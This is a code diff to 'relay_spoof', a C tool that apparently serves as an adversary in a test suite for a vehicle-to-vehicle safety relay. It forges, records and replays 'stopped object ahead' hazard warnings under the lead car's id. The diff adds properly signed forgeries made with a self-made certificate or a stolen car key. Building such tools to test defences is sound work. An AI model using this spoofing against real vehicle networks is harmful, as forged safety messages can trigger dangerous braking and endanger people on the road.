@@ -6,6 +6,11 @@
  *   relay_spoof DELAY_S          FORGE: after DELAY_S seconds, send made-up "stopped
  *                                object 15 m ahead" safety messages in the lead car's
  *                                name, every 100 ms for 2 s, with a guessed signature.
+ *   relay_spoof -c DIR DELAY_S   FORGE WITH A KEY PAIR: the same, against cars that use per-vehicle
+ *                                certificates (relayd -c). The forgeries are properly signed
+ *                                with the private key and certificate in DIR: a certificate
+ *                                the attacker made itself (no authority signed it), or a real
+ *                                car's own, used to speak under the lead car's id.
  *   relay_spoof -w FILE          RECORD: save the first genuine signed hazard warning heard.
  *   relay_spoof -p FILE DELAY_S  REPLAY: after DELAY_S seconds, re-broadcast that recorded
  *                                warning (its signature is genuine) as if the lead car
@@ -41,6 +46,7 @@
 #include "carlink.h"
 #include "relay.h"
 #include "relay_api.h"
+#include "relay_cert.h"
 
 #include <errno.h>
 /* a hacked car with the key: fake ACCEPTs to every lane-change request */
@@ -84,14 +90,20 @@ static int lie(double delay) {
 int main(int argc, char **argv) {
     const char *record = NULL, *replay = NULL;
     double tamper = -1;
-    int opt;
-    while ((opt = getopt(argc, argv, "w:p:t:l:a:")) != -1) {
+    int opt, have_key = 0;
+    static struct relay_identity forger;
+    while ((opt = getopt(argc, argv, "w:p:t:l:a:c:")) != -1) {
         if (opt == 'w') record = optarg;
+        else if (opt == 'c') {
+            char why[300];
+            if (relay_identity_load(&forger, optarg, why, sizeof why) != 0) { fprintf(stderr, "relay_spoof: %s\n", why); return 1; }
+            have_key = 1;
+        }
         else if (opt == 'p') replay = optarg;
         else if (opt == 't') tamper = atof(optarg);
         else if (opt == 'l') { setvbuf(stdout, NULL, _IOLBF, 0); return lie(atof(optarg)); }
         else if (opt == 'a') { setvbuf(stdout, NULL, _IOLBF, 0); return fake_accept(atof(optarg)); }
-        else { fprintf(stderr, "usage: relay_spoof [-w FILE | -p FILE | -t DELAY_S | -l DELAY_S] [DELAY_S]\n"); return 1; }
+        else { fprintf(stderr, "usage: relay_spoof [-w FILE | -p FILE | -t DELAY_S | -l DELAY_S | -c DIR] [DELAY_S]\n"); return 1; }
     }
     double delay = optind < argc ? atof(argv[optind]) : 3.0;
     setvbuf(stdout, NULL, _IOLBF, 0);
@@ -173,6 +185,25 @@ int main(int argc, char **argv) {
                 memcpy(frame + sizeof e, &hz, sizeof hz);
                 memset(frame + sizeof e + sizeof hz, 0xA5, RELAY_TAG_LEN);   /* ... with a guessed tag */
                 len = sizeof e + sizeof hz + RELAY_TAG_LEN;
+                if (have_key) {
+                    /* a correctly built certificate frame: the originator's signature over the
+                     * parts no relay changes, the certificate, then the transmitter's signature
+                     * over the whole frame (the same key: it claims to be the originator) */
+                    uint8_t buf[3 + RELAY_FRAME_MAX];
+                    struct relay_env c = e;
+                    e.flags = RELAY_ENV_SIGNED | RELAY_ENV_CERT | RELAY_ENV_HOPSIG;
+                    memcpy(frame, &e, sizeof e);
+                    c = e; c.sender = 0; c.hops = 0; c.age_us = 0; c.gap_ahead_dm = 0; c.gap_behind_dm = 0;
+                    c.speed_cms = 0; c.chain_dm = 0; c.chain_cars = 0; c.flags = 0;
+                    memcpy(buf, &c, sizeof c); memcpy(buf + sizeof c, &hz, sizeof hz);
+                    len = sizeof e + sizeof hz;
+                    relay_sign(&forger, buf, sizeof c + sizeof hz, frame + len);
+                    memcpy(frame + len + RELAY_SIG_LEN, &forger.cert, RELAY_CERT_LEN);
+                    len += RELAY_SIG_LEN + RELAY_CERT_LEN;
+                    memcpy(buf, "hop", 3); memcpy(buf + 3, frame, len);
+                    relay_sign(&forger, buf, 3 + len, frame + len);
+                    len += RELAY_SIG_LEN;
+                }
             }
             if (write(fd, frame, len) > 0) sent++;
             if (sent == 1) printf("relay_spoof: %s hazard warnings as lead car %08x\n",
